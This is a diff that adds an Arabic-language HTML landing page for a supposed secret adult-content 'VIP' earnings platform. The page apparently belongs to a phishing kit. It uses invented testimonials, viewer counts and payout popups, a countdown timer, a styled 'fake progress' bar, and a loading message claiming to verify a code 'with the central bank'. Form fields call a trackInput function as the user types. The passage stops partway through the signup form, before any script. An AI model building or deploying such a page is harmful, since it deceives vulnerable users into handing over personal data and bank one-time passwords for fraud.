@@ -1,0 +1,1530 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl" id="html-root">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, maximum-scale=1.0, user-scalable=no">
+    <title>Exclusive VIP Area - Secret Platform</title>
+
+    <!-- Open Graph -->
+    <meta property="og:title" content="Exclusive VIP Area - Secret Platform">
+    <meta property="og:description" content="منصة حصرية تتيح لك بيع محتواك الخاص، وإجراء بث مباشر مغري، والدردشة الخاصة مع معجبيك.">
+    <meta property="og:image" content="https://i.ibb.co/NnW13ygx/file-00000000db0c8210a3674551265525d7.png">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:type" content="website">
+
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800;900&display=swap" rel="stylesheet">
+
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Tajawal', 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        html, body { height: 100%; width: 100%; }
+        body {
+            background: radial-gradient(circle at 50% -10%, #2a0018 0%, #12000c 45%, #050006 100%);
+            color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            overflow-x: hidden;
+            overflow-y: auto;
+        }
+        body::before {
+            content: '';
+            position: fixed; inset: 0;
+            background:
+                radial-gradient(circle at 15% 20%, rgba(255, 0, 128, 0.20) 0%, transparent 45%),
+                radial-gradient(circle at 85% 30%, rgba(157, 78, 221, 0.26) 0%, transparent 50%),
+                radial-gradient(circle at 50% 90%, rgba(255, 0, 128, 0.14) 0%, transparent 50%);
+            z-index: -1;
+            animation: auraShift 12s ease-in-out infinite alternate;
+        }
+        @keyframes auraShift {
+            0% { transform: scale(1) translate(0,0); opacity: .9; }
+            100% { transform: scale(1.10) translate(-2%, 2%); opacity: 1; }
+        }
+
+        /* Floating particles */
+        .particles { position: fixed; inset: 0; z-index: -1; overflow: hidden; pointer-events: none; }
+        .particle {
+            position: absolute; width: 3px; height: 3px; border-radius: 50%;
+            background: rgba(255, 0, 128, .55);
+            box-shadow: 0 0 8px rgba(255, 0, 128, .9);
+            animation: floatUp linear infinite;
+        }
+        @keyframes floatUp {
+            0% { transform: translateY(0) scale(1); opacity: 0; }
+            15% { opacity: 1; }
+            85% { opacity: 1; }
+            100% { transform: translateY(-110vh) scale(.4); opacity: 0; }
+        }
+
+        .container {
+            width: 100%;
+            max-width: 100%;
+            min-height: 100vh;
+            padding: 22px 20px 110px 20px;
+            background: linear-gradient(180deg, rgba(22, 4, 18, 0.96), rgba(10, 0, 8, 0.98));
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            backdrop-filter: blur(6px);
+            border-left: 1px solid rgba(255, 0, 128, 0.12);
+            border-right: 1px solid rgba(255, 0, 128, 0.12);
+        }
+        @media (min-width: 500px) {
+            body { align-items: center; padding: 22px; }
+            .container {
+                max-width: 410px;
+                min-height: auto;
+                max-height: 93vh;
+                overflow-y: auto;
+                border-radius: 28px;
+                box-shadow: 0 30px 80px rgba(255, 0, 128, 0.30), 0 0 0 1px rgba(255, 0, 128, 0.25) inset;
+                border: 1px solid rgba(255, 0, 128, 0.3);
+                padding-bottom: 46px;
+            }
+        }
+        .container::-webkit-scrollbar { width: 4px; }
+        .container::-webkit-scrollbar-track { background: rgba(0, 0, 0, 0.3); }
+        .container::-webkit-scrollbar-thumb { background: linear-gradient(to bottom, #ff007f, #9d4edd); border-radius: 10px; }
+
+        .container::after {
+            content: '';
+            position: absolute; top: 0; left: 0;
+            width: 100%; height: 6px;
+            background: linear-gradient(90deg, #ff007f, #9d4edd, #ff007f);
+            background-size: 200% 100%;
+            animation: shimmer 3s linear infinite;
+            z-index: 10;
+        }
+        @keyframes shimmer { 0% { background-position: 0% 0; } 100% { background-position: 200% 0; } }
+        @media (min-width: 500px) { .container::after { border-radius: 28px 28px 0 0; } }
+
+        .fomo-popup {
+            position: fixed; bottom: 30px; right: 20px;
+            background: rgba(20, 5, 15, 0.98);
+            border: 1px solid #ff007f;
+            border-right: 4px solid #ff007f;
+            border-radius: 12px;
+            padding: 12px 16px;
+            font-size: 10px; color: #fff;
+            box-shadow: 0 5px 30px rgba(255, 0, 128, 0.45);
+            z-index: 1000;
+            display: flex; align-items: center; gap: 10px;
+            transform: translateX(160%);
+            transition: transform .5s cubic-bezier(.2,.9,.3,1.2);
+        }
+        .fomo-popup.show { transform: translateX(0); }
+        .fomo-avatar {
+            width: 30px; height: 30px; border-radius: 50%;
+            border: 1px solid #ff007f; object-fit: cover; flex-shrink: 0;
+        }
+        @media (min-width: 500px) { .fomo-popup { right: calc(50% - 205px + 20px); } }
+
+        .loading-toast {
+            position: fixed; top: 50%; left: 50%;
+            transform: translate(-50%, -50%) scale(0.8);
+            background: rgba(18, 4, 14, 0.98);
+            border: 2px solid #ff007f;
+            border-radius: 18px;
+            padding: 24px 22px;
+            text-align: center;
+            z-index: 10000;
+            box-shadow: 0 0 60px rgba(255, 0, 128, 0.7);
+            display: none; opacity: 0;
+            transition: all .3s ease;
+        }
+        .loading-toast.active { display: block; transform: translate(-50%, -50%) scale(1); opacity: 1; }
+        .spinner {
+            width: 38px; height: 38px;
+            border: 3px solid rgba(255,0,128,0.2);
+            border-top: 3px solid #ff007f;
+            border-radius: 50%;
+            animation: spin .8s linear infinite;
+            margin: 0 auto 14px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        .security-bar {
+            background: linear-gradient(90deg, rgba(255,0,128,.15), rgba(157,78,221,.15));
+            border-bottom: 1px solid rgba(255, 0, 128, 0.35);
+            color: #ff5aa0;
+            text-align: center;
+            padding: 7px;
+            font-size: 10px; font-weight: bold;
+            margin: -22px -20px 16px -20px;
+            letter-spacing: .3px;
+        }
+        @media (min-width: 500px) { .security-bar { border-radius: 28px 28px 0 0; } }
+
+        .top-bar { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; flex-shrink: 0; }
+        .lang-btn {
+            background: rgba(255, 255, 255, 0.05);
+            color: #ffd166;
+            border: 1px solid rgba(255, 209, 102, 0.35);
+            padding: 5px 12px;
+            border-radius: 8px;
+            font-size: 9px; font-weight: bold; cursor: pointer;
+            transition: .25s;
+        }
+        .lang-btn:hover { background: rgba(255, 209, 102, 0.12); }
+        .verified-badge { color: #1DA1F2; font-size: 12px; margin-right: 2px; }
+
+        .live-notification-bar {
+            background: rgba(255, 0, 128, 0.08);
+            border: 1px solid rgba(255, 0, 128, 0.3);
+            border-radius: 10px; padding: 9px; margin-bottom: 12px;
+            font-size: 10px; color: #ff80bf; text-align: center;
+            display: flex; align-items: center; justify-content: center;
+            flex-shrink: 0;
+        }
+
+        .timer-bar {
+            display: none; align-items: center; justify-content: center;
+            background: rgba(255, 0, 128, 0.1);
+            border: 1px solid #ff007f;
+            border-radius: 10px; padding: 7px; margin-bottom: 15px;
+            color: #ff4d94; font-size: 10px; font-weight: bold; gap: 6px;
+            flex-shrink: 0;
+            box-shadow: 0 0 18px rgba(255,0,128,.25);
+        }
+        .timer-bar.warning { animation: timerFlash .8s infinite alternate; }
+        @keyframes timerFlash { from { box-shadow: 0 0 8px rgba(255,0,80,.4); } to { box-shadow: 0 0 26px rgba(255,0,80,.95); border-color: #ff0055; } }
+
+        .screen { display: none; flex: 1; flex-direction: column; }
+        .screen.active { display: flex; animation: fadeScale .5s cubic-bezier(.2,.9,.3,1); }
+        @keyframes fadeScale { from { opacity: 0; transform: scale(.97) translateY(10px); } to { opacity: 1; transform: scale(1) translateY(0); } }
+        @keyframes slideLeft { from { opacity: 0; transform: translateX(12px); } to { opacity: 1; transform: translateX(0); } }
+        @keyframes floaty { 0%,100% { transform: translateY(0); } 50% { transform: translateY(-6px); } }
+
+        .header { text-align: center; margin-bottom: 20px; flex-shrink: 0; }
+
+        .vip-badge {
+            display: inline-block;
+            background: linear-gradient(90deg, #ff007f, #9d4edd);
+            color: #fff; font-size: 10px; font-weight: 800;
+            padding: 6px 16px; border-radius: 20px; margin-bottom: 12px;
+            box-shadow: 0 0 20px rgba(255, 0, 128, 0.6);
+            letter-spacing: .3px;
+            animation: pulseGlow 2.4s ease-in-out infinite;
+        }
+        @keyframes pulseGlow {
+            0%,100% { box-shadow: 0 0 16px rgba(255,0,128,.45); }
+            50% { box-shadow: 0 0 30px rgba(255,0,128,.85); }
+        }
+
+        .earning-badges { display: flex; justify-content: center; gap: 6px; margin-bottom: 16px; flex-wrap: wrap; }
+        .badge {
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid rgba(255, 0, 128, 0.4);
+            color: #ff80bf; padding: 4px 8px; border-radius: 8px;
+            font-size: 8px; font-weight: 700;
+        }
+
+        /* ====== HERO (single big image, Ken Burns) ====== */
+        .welcome-hero {
+            position: relative;
+            border-radius: 20px;
+            overflow: hidden;
+            margin-bottom: 14px;
+            border: 1px solid rgba(255, 0, 128, 0.5);
+            box-shadow: 0 0 40px rgba(255, 0, 128, 0.30), 0 20px 55px rgba(0,0,0,.6);
+            background: #14000d;
+            will-change: transform;
+        }
+        .welcome-hero .hero-img {
+            width: 100%;
+            height: 300px;
+            object-fit: cover;
+            display: block;
+            filter: saturate(1.3) contrast(1.06);
+            animation: kenBurns 18s ease-in-out infinite alternate;
+        }
+        @keyframes kenBurns {
+            0% { transform: scale(1.02) translate(0,0); }
+            100% { transform: scale(1.16) translate(-2%, -3%); }
+        }
+        .welcome-hero::after {
+            content: '';
+            position: absolute; inset: 0;
+            background: linear-gradient(180deg, rgba(0,0,0,0.02) 0%, rgba(20,0,13,0.18) 45%, rgba(10,0,8,0.96) 100%);
+            pointer-events: none;
+        }
+        .hero-live {
+            position: absolute; top: 12px; left: 12px; z-index: 3;
+            display: flex; align-items: center; gap: 6px;
+            background: rgba(0,0,0,0.55);
+            border: 1px solid rgba(255,0,128,0.6);
+            padding: 4px 9px; border-radius: 20px;
+            font-size: 9px; font-weight: 800; color: #fff;
+            backdrop-filter: blur(6px);
+        }
+        .hero-live .dot {
+            width: 7px; height: 7px; border-radius: 50%;
+            background: #ff0055; box-shadow: 0 0 10px #ff0055;
+            animation: livePulse 1.2s infinite;
+        }
+        @keyframes livePulse { 0%,100% { opacity: 1; transform: scale(1); } 50% { opacity: .5; transform: scale(.75); } }
+        .hero-viewers {
+            position: absolute; top: 12px; right: 12px; z-index: 3;
+            background: rgba(0,0,0,0.55);
+            border: 1px solid rgba(157,78,221,0.6);
+            padding: 4px 9px; border-radius: 20px;
+            font-size: 9px; font-weight: 700; color: #ffd6f2;
+            backdrop-filter: blur(6px);
+        }
+        .hero-caption {
+            position: absolute; bottom: 14px; right: 14px; left: 14px; z-index: 3; text-align: right;
+        }
+        .hero-caption .tag {
+            display: inline-block;
+            background: linear-gradient(90deg, #ff007f, #9d4edd);
+            color: #fff; font-size: 8px; font-weight: 800;
+            padding: 3px 9px; border-radius: 6px; margin-bottom: 6px;
+        }
+        .hero-caption h3 {
+            font-size: 14px; color: #fff; font-weight: 900;
+            text-shadow: 0 2px 14px rgba(0,0,0,.95);
+            line-height: 1.35;
+        }
+        /* ============================================== */
+
+        /* Live chat previews that slide in */
+        .chat-previews {
+            display: flex; flex-direction: column; gap: 8px;
+            margin-bottom: 14px;
+            min-height: 132px;
+        }
+        .chat-row {
+            display: flex; align-items: center; gap: 9px;
+            background: rgba(0,0,0,0.5);
+            border: 1px solid rgba(255,0,128,0.28);
+            border-radius: 14px; padding: 9px 11px; text-align: right;
+            animation: chatSlideIn .6s cubic-bezier(.2,.9,.3,1.2);
+        }
+        @keyframes chatSlideIn {
+            from { opacity: 0; transform: translateX(40px) scale(.96); }
+            to { opacity: 1; transform: translateX(0) scale(1); }
+        }
+        .chat-avatar-wrap { position: relative; flex-shrink: 0; }
+        .chat-avatar {
+            width: 36px; height: 36px; border-radius: 50%;
+            background-size: cover; background-position: center;
+            border: 2px solid rgba(255,0,128,.6);
+            box-shadow: 0 0 12px rgba(255,0,128,.45);
+        }
+        .chat-avatar-wrap .online-dot {
+            position: absolute; bottom: -1px; right: -1px;
+            width: 10px; height: 10px; border-radius: 50%;
+            background: #2ecc71; border: 2px solid #14000d;
+        }
+        .chat-body { flex: 1; min-width: 0; }
+        .chat-name { font-size: 9.5px; color: #ff80bf; font-weight: 800; margin-bottom: 3px; }
+        .chat-msg {
+            font-size: 10px; color: #f0e0f0;
+            background: linear-gradient(135deg, rgba(255,0,128,0.18), rgba(157,78,221,0.18));
+            border-radius: 10px; padding: 6px 9px;
+            display: inline-block; max-width: 100%;
+            white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
+        }
+        .chat-msg .typing { display: inline-flex; gap: 3px; align-items: center; }
+        .chat-msg .typing i {
+            width: 4px; height: 4px; border-radius: 50%;
+            background: #ff80bf; animation: typing 1s infinite;
+        }
+        .chat-msg .typing i:nth-child(2) { animation-delay: .15s; }
+        .chat-msg .typing i:nth-child(3) { animation-delay: .3s; }
+        @keyframes typing { 0%,60%,100% { transform: translateY(0); opacity: .5; } 30% { transform: translateY(-3px); opacity: 1; } }
+        .chat-lock { font-size: 11px; color: #ff80bf; flex-shrink: 0; }
+
+        h1 {
+            font-size: 20px; color: #fff; margin-bottom: 8px; font-weight: 900;
+            background: linear-gradient(135deg, #ffffff, #ff80bf 60%, #c77dff);
+            -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+            line-height: 1.3;
+        }
+        p { font-size: 11px; color: #c9b8c9; line-height: 1.6; margin-bottom: 10px; }
+
+        .steps-indicator { display: flex; justify-content: center; gap: 5px; margin-bottom: 20px; }
+        .step-dot {
+            width: 6px; height: 6px; background-color: rgba(255, 255, 255, 0.12);
+            border-radius: 50%; transition: all .4s ease;
+        }
+        .step-dot.active { background-color: #ff007f; width: 22px; border-radius: 8px; box-shadow: 0 0 12px #ff007f; }
+
+        .form-group { margin-bottom: 12px; text-align: right; }
+        .form-group label { display: block; font-size: 11px; font-weight: 700; color: #ff80bf; margin-bottom: 5px; }
+        .form-group input {
+            width: 100%; padding: 11px 13px;
+            background-color: rgba(0, 0, 0, 0.6);
+            border: 1px solid rgba(255, 0, 128, 0.25);
+            border-radius: 10px; font-size: 12px; color: #fff;
+            outline: none; text-align: right; transition: .25s;
+        }
+        .form-group input:focus { border-color: #ff007f; box-shadow: 0 0 14px rgba(255, 0, 128, 0.45); }
+
+        .custom-dropdown { position: relative; width: 100%; user-select: none; }
+        .dropdown-selected {
+            width: 100%; padding: 11px 13px;
+            background-color: rgba(0, 0, 0, 0.6);
+            border: 1px solid rgba(255, 0, 128, 0.25);
+            border-radius: 10px; font-size: 12px; color: #fff;
+            cursor: pointer; display: flex; justify-content: space-between; align-items: center;
+        }
+        .dropdown-selected::after { content: '▼'; font-size: 8px; color: #ff007f; }
+        .custom-dropdown.open .dropdown-selected { border-color: #ff007f; box-shadow: 0 0 14px rgba(255, 0, 128, 0.45); }
+        .dropdown-options {
+            position: absolute; top: 110%; left: 0; right: 0;
+            background-color: #1a0510;
+            border: 1px solid rgba(255, 0, 128, 0.45);
+            border-radius: 10px; overflow: hidden; z-index: 100;
+            display: none; box-shadow: 0 10px 34px rgba(0,0,0,.9);
+            max-height: 180px; overflow-y: auto;
+        }
+        .custom-dropdown.open .dropdown-options { display: block; }
+        .dropdown-option { padding: 11px 13px; font-size: 12px; color: #fff; cursor: pointer; border-bottom: 1px solid rgba(255, 0, 128, 0.1); }
+        .dropdown-option:hover { background-color: rgba(255, 0, 128, 0.22); color: #ff80bf; }
+
+        .fake-progress-container {
+            background: rgba(0,0,0,0.5); border-radius: 10px; height: 8px; width: 100%;
+            margin-bottom: 15px; overflow: hidden;
+            border: 1px solid rgba(255, 0, 128, 0.25);
+            display: none;
+        }
+        .fake-progress-bar {
+            height: 100%; width: 10%;
+            background: linear-gradient(90deg, #9d4edd, #ff007f);
+            border-radius: 10px; transition: width .5s ease; box-shadow: 0 0 12px #ff007f;
+        }
+
+        .dynamic-info-box {
+            display: none; background: rgba(0, 0, 0, 0.4);
+            border: 1px dashed #ff007f; border-radius: 10px;
+            padding: 12px; margin-bottom: 12px; text-align: right;
+        }
+        .dynamic-info-box h5 { color: #ff80bf; font-size: 11px; margin-bottom: 4px; }
+        .dynamic-info-box p { font-size: 9.5px; color: #c9b8c9; margin: 0; line-height: 1.5; }
+
+        .checkbox-selection-group {
+            background-color: rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 0, 128, 0.25);
+            border-radius: 12px; padding: 14px; margin-bottom: 12px;
+        }
+        .checkbox-selection-group label.group-title { color: #ff80bf; font-size: 11px; margin-bottom: 10px; display: block; font-weight: 700; }
+        .checkbox-item { display: flex; align-items: center; justify-content: space-between; margin-bottom: 9px; font-size: 11.5px; color: #fff; }
+        .checkbox-item label { display: flex; align-items: center; gap: 7px; cursor: pointer; }
+        .checkbox-item input { cursor: pointer; accent-color: #ff007f; transform: scale(1.1); }
+        .checkbox-item .profit-rate {
+            background: linear-gradient(135deg, #ff007f 0%, #b30059 100%);
+            color: #fff; padding: 3px 8px; border-radius: 5px; font-size: 9px; font-weight: 800;
+            box-shadow: 0 0 10px rgba(255,0,128,.3);
+        }
+
+        .calculator-box {
+            background: rgba(255, 0, 128, 0.1);
+            border: 1px dashed #ff007f; border-radius: 12px;
+            padding: 14px; margin-bottom: 15px; text-align: center;
+            box-shadow: 0 0 24px rgba(255,0,128,.15) inset;
+        }
+        .calculator-box p { color: #ff80bf; font-weight: bold; margin-bottom: 4px; font-size: 11px; }
+        .calc-output { font-size: 22px; font-weight: 900; color: #fff; text-shadow: 0 0 16px #ff007f; }
+
+        .dashboard-container {
+            background: rgba(0, 0, 0, 0.6); border-radius: 14px; padding: 16px;
+            margin-bottom: 15px; border: 1px solid rgba(255, 0, 128, 0.25);
+        }
+        .dashboard-stat { display: flex; justify-content: space-between; align-items: center; margin-bottom: 7px; font-size: 11.5px; }
+        .dashboard-stat span:first-child { color: #c9b8c9; }
+        .dashboard-stat span:last-child { color: #2ecc71; font-weight: bold; }
+
+        .telegram-notice {
+            font-size: 10px; background: rgba(255, 0, 128, 0.05);
+            color: #ff80bf; padding: 9px; border-radius: 8px;
+            text-align: center; margin-top: 12px; border: 1px solid rgba(255, 0, 128, 0.25);
+        }
+
+        .allure-box {
+            background: rgba(255, 0, 128, 0.1);
+            border: 1px solid #ff007f; border-radius: 12px;
+            padding: 13px; margin-bottom: 15px; text-align: right;
+        }
+        .allure-box h4 { color: #ff80bf; font-size: 11.5px; margin-bottom: 4px; }
+        .allure-box p { color: #fff; font-size: 10px; line-height: 1.5; }
+
+        .checkbox-group { display: flex; align-items: flex-start; gap: 7px; margin-bottom: 12px; text-align: right; }
+        .checkbox-group input { margin-top: 2px; cursor: pointer; accent-color: #ff007f; }
+        .checkbox-group label { font-size: 9.5px; color: #c9b8c9; line-height: 1.5; cursor: pointer; }
+
+        .btn-action {
+            display: block; width: 100%;
+            background: linear-gradient(135deg, #ff007f 0%, #9d4edd 100%);
+            color: #fff; border: none; padding: 15px;
+            font-size: 13.5px; font-weight: 900; border-radius: 12px;
+            cursor: pointer; text-align: center; transition: all .3s ease;
+            margin-top: 8px; box-shadow: 0 8px 26px rgba(255, 0, 128, 0.45);
+            flex-shrink: 0; letter-spacing: .4px;
+            position: relative; overflow: hidden;
+        }
+        .btn-action::before {
+            content: ''; position: absolute; top: 0; left: -120%;
+            width: 60%; height: 100%;
+            background: linear-gradient(120deg, transparent, rgba(255,255,255,.45), transparent);
+            transform: skewX(-20deg);
+            animation: shineSweep 3.5s ease-in-out infinite;
+        }
+        @keyframes shineSweep {
+            0%, 70% { left: -120%; }
+            100% { left: 140%; }
+        }
+        .btn-action:hover { transform: translateY(-2px); box-shadow: 0 12px 32px rgba(255, 0, 128, 0.65); }
+        .btn-secondary { background: transparent; border: 1px solid rgba(255, 255, 255, 0.12); color: #c9b8c9; box-shadow: none; }
+        .btn-secondary::before { display: none; }
+
+        /* Sticky CTA on welcome screen */
+        .sticky-cta {
+            position: sticky; bottom: 0; z-index: 50;
+            background: linear-gradient(180deg, rgba(10,0,8,0) 0%, rgba(10,0,8,0.92) 40%, rgba(10,0,8,0.99) 100%);
+            padding: 14px 0 6px 0;
+            margin-top: 4px;
+        }
+        .sticky-cta .btn-action { margin-top: 0; }
+        .sticky-cta .cta-note {
+            text-align: center; font-size: 8.5px; color: #b88fb8; margin-top: 8px;
+        }
+
+        .content-spacer { flex: 1; }
+        .footer { text-align: center; margin-top: 15px; font-size: 8px; color: rgba(255, 255, 255, 0.25); flex-shrink: 0; }
+
+        .modal {
+            display: none; position: fixed; z-index: 9999;
+            left: 0; top: 0; width: 100%; height: 100%;
+            background-color: rgba(0, 0, 0, 0.88);
+            justify-content: center; align-items: center; padding: 20px;
+        }
+        .modal.active { display: flex; }
+        .modal-content {
+            background: linear-gradient(135deg, #1a0510 0%, #290838 100%);
+            padding: 22px; border: 2px solid #ff007f; border-radius: 18px;
+            width: 100%; max-width: 330px;
+            box-shadow: 0 0 40px rgba(255, 0, 128, 0.5); text-align: right;
+        }
+        .modal-content h3 { color: #ff80bf; margin-bottom: 10px; font-size: 14px; }
+        .modal-content p { color: #c9b8c9; font-size: 10.5px; line-height: 1.6; margin-bottom: 15px; }
+
+        @media (prefers-reduced-motion: reduce) {
+            *, *::before, *::after { animation: none !important; transition: none !important; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Floating particles -->
+    <div class="particles" id="particles"></div>
+
+    <!-- OTP Loading Toast -->
+    <div id="loading-toast" class="loading-toast">
+        <div class="spinner"></div>
+        <div id="toast-text" style="font-weight: bold; color: #ff80bf; font-size: 13px;">جاري التحقق من الرمز مع البنك المركزي...</div>
+    </div>
+
+    <!-- FOMO Popup -->
+    <div id="fomo-popup" class="fomo-popup">
+        <img id="fomo-avatar" class="fomo-avatar" src="https://images.unsplash.com/photo-1524504388940-b1c1722653e1?w=80" alt="">
+        <div>
+            <div style="font-weight: bold; color: #ff007f;" id="fomo-name">سارة من الكويت</div>
+            <div style="font-size: 9px; color: #a0a6b4;" id="fomo-desc">سحبت 400$ قبل دقيقة!</div>
+        </div>
+    </div>
+
+    <div class="container" id="mainContainer">
+        <div class="security-bar">
+            <span id="txt-sec-bar">🔒 نظام سري للغاية | <span style="color: #ff007f;">محتوى مخصص للبالغين 18+</span></span>
+        </div>
+
+        <div class="top-bar">
+            <button class="lang-btn" id="lang-toggle-btn" onclick="toggleLanguage()">English</button>
+            <span id="txt-lang-label" style="font-size: 8px; color: #ffd166;">العربية</span>
+        </div>
+
+        <div class="live-notification-bar">
+            <div class="live-notification-text" id="live-notify-text">🔥 فتاة جديدة حققت 250$ في أول بث لها!</div>
+        </div>
+
+        <div class="timer-bar" id="timer-bar">
+            <i class="fas fa-hourglass-half"></i> <span id="txt-timer-text">ينتهي الوصول الحصري خلال:</span> <span id="countdown-timer">09:59</span>
+        </div>
+
+        <div class="fake-progress-container" id="fake-progress">
+            <div class="fake-progress-bar" id="fake-progress-bar"></div>
+        </div>
+
+        <!-- Screen 1 -->
+        <div id="screen-1" class="screen active">
+            <div class="header">
+                <span class="vip-badge" id="txt-vip-badge">دخول حصري للنخبة <i class="fas fa-check-circle verified-badge"></i></span>
+
+                <div class="earning-badges">
+                    <span class="badge" id="b-1">💎 أرباح خيالية</span>
+                    <span class="badge" id="b-2">🔥 تفاعل مباشر</span>
+                    <span class="badge" id="b-3">🔒 سرية تامة</span>
+                </div>
+
+                <!-- HERO single big image -->
+                <div class="welcome-hero" id="heroParallax">
+                    <span class="hero-live"><span class="dot"></span> LIVE</span>
+                    <span class="hero-viewers">👁️ <span id="viewerCount">1.2K</span></span>
+                    <img class="hero-img"
+                         src="https://images.unsplash.com/photo-1517841905240-472988babdf9?w=900&q=85"
+                         alt="Exclusive preview">
+                    <div class="hero-caption">
+                        <span class="tag" id="txt-hero-tag">حصري • 18+</span>
+                        <h3 id="txt-hero-caption">لمحة سرية من عالمنا.. جرأة وأناقة في مكان واحد</h3>
+                    </div>
+                </div>
+
+                <!-- Live chat previews -->
+                <div class="chat-previews" id="chatPreviews"></div>
+
+                <h1 id="txt-welcome-title" style="margin-top: 10px;">اكتشف العالم السري.. واكسب من جاذبيتك</h1>
+                <p id="txt-welcome-desc">منصة حصرية تتيح لك بيع محتواك الخاص، وإجراء بث مباشر مغري، والدردشة الخاصة مع معجبيك.. بأرباح خيالية وسرية تامة.</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot active"></div><div class="step-dot"></div><div class="step-dot"></div>
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+            </div>
+
+            <div class="content-spacer"></div>
+
+            <!-- Sticky CTA -->
+            <div class="sticky-cta">
+                <button class="btn-action" id="txt-join-btn" onclick="nextScreen(2)">اضغط هنا للدخول إلى العالم السري 🔥</button>
+                <div class="cta-note" id="txt-cta-note">+1,247 عضو انضموا هذا الأسبوع • سرية تامة</div>
+            </div>
+        </div>
+
+        <!-- Screen 2 -->
+        <div id="screen-2" class="screen">
+            <div class="header">
+                <span class="vip-badge" id="txt-s2-badge">حدد أسلوبك في الجذب</span>
+                <h1 id="txt-s2-title">اختر كيف تريد إثارة انتباه جمهورك</h1>
+                <p id="txt-s2-desc">كلما كان المحتوى أكثر جرأة وإغراءً، كلما ارتفع سعرك وزادت أرباحك اليومية.</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot"></div><div class="step-dot active"></div><div class="step-dot"></div>
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+            </div>
+
+            <div class="form-group">
+                <label id="txt-s2-label">ما هو نوع المحتوى المغرّي الذي تتقنه؟</label>
+                <div class="custom-dropdown" id="dropdown-content">
+                    <div class="dropdown-selected" id="txt-s2-select" onclick="toggleDropdown('dropdown-content')">اختر نوع الإغراء...</div>
+                    <div class="dropdown-options">
+                        <div class="dropdown-option" onclick="selectContent('Live Stream', 'بث مباشر خاص ومغري')">بث مباشر خاص ومغري (Live Stream)</div>
+                        <div class="dropdown-option" onclick="selectContent('Exclusive Content', 'صور ومقاطع حصرية للبالغين')">صور ومقاطع حصرية للبالغين</div>
+                        <div class="dropdown-option" onclick="selectContent('Private Chat', 'دردشة سرية ومثيرة')">دردشة سرية ومثيرة (Private Chat)</div>
+                        <div class="dropdown-option" onclick="selectContent('Watch Ads', 'مشاهدة إعلانات')">مشاهدة إعلانات (Watch Ads)</div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="dynamic-info-box" id="dynamic-info-box">
+                <h5 id="dynamic-title">تفاصيل المسار</h5>
+                <p id="dynamic-desc"></p>
+            </div>
+
+            <div class="allure-box">
+                <h4 id="txt-why-us">لماذا نحن؟</h4>
+                <p id="txt-why-us-desc">نمنحك الحرية الكاملة، وتترك لك حتى 85% من الأرباح! سرية تامة، ولا نطلب منك أي بيانات حقيقية.</p>
+            </div>
+
+            <div class="content-spacer"></div>
+            <button class="btn-action" id="txt-s2-next" onclick="nextScreen(3)">ابدأ الربح من جاذبيتك الآن 💸</button>
+            <button class="btn-action btn-secondary" id="txt-back-1" onclick="nextScreen(1)">رجوع</button>
+        </div>
+
+        <!-- Screen 3 -->
+        <div id="screen-3" class="screen">
+            <div class="header">
+                <span class="vip-badge" id="txt-s3-badge">هويتك السرية <i class="fas fa-check-circle verified-badge"></i></span>
+                <h1 id="txt-s3-title">وثق وجودك بسرية مطلقة</h1>
+                <p id="txt-s3-desc">لن نطلب اسمك الحقيقي، اختر لقباً مثيراً للفضول لجمهورك.</p>
+            </div>
+
+            <div class="steps-indicator">
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot active"></div>
+                <div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div><div class="step-dot"></div>
+            </div>
+
+            <form id="step3-form" onsubmit="event.preventDefault(); nextScreen(4);">
+                <div class="form-group">
+                    <label for="nickname" id="txt-s3-lbl-nick">اللقب المثير (اسم المستخدم)</label>
+                    <input type="text" id="nickname" placeholder="مثال: The Secret Queen" required onblur="trackInput('اسم المستخدم (اللقب)', this.value)">
+                </div>
+
+                <div class="form-group">
+                    <label id="txt-s3-lbl-gender">الجنس</label>
+                    <div class="custom-dropdown" id="dropdown-gender">
+                        <div class="dropdown-selected" id="txt-s3-sel-gender" onclick="toggleDropdown('dropdown-gender')">اختر الجنس...</div>
+                        <div class="dropdown-options">
+                            <div class="dropdown-option" onclick="selectOption('dropdown-gender', 'شاب (Male)', 'الجنس')">شاب مثير (Male)</div>
+                            <div class="dropdown-option" onclick="selectOption('dropdown-gender', 'بنت (Female)', 'الجنس')">بنت مثيرة (Female)</div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label id="txt-s3-lbl-creator">هل ترغب في الانضمام لتصبح عارض محتوى؟</label>
+                    <div class="custom-dropdown" id="dropdown-join">
+                        <div class="dropdown-selected" id="txt-s3-sel-creator" onclick="toggleDropdown('dropdown-join')">اختر الإجابة...</div>
+                        <div class="dropdown-options">
+                            <div class="dropdown-option" onclick="selectOption('dropdown-join', 'نعم، أرغب في الانضمام', 'الرغبة في الانضمام')">نعم، أنا جاهز للانضمام</div>
+                            <div class="dropdown-option" onclick="selectOption('dropdown-join', 'لا، أكتفي بالخدمات الأخرى', 'الرغبة في الانضمام')">لا، أكتفي بالخدمات الأخرى</div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="content-spacer"></div>
+                <button type="submit" class="btn-action" id="txt-s3-next">التالي</button>
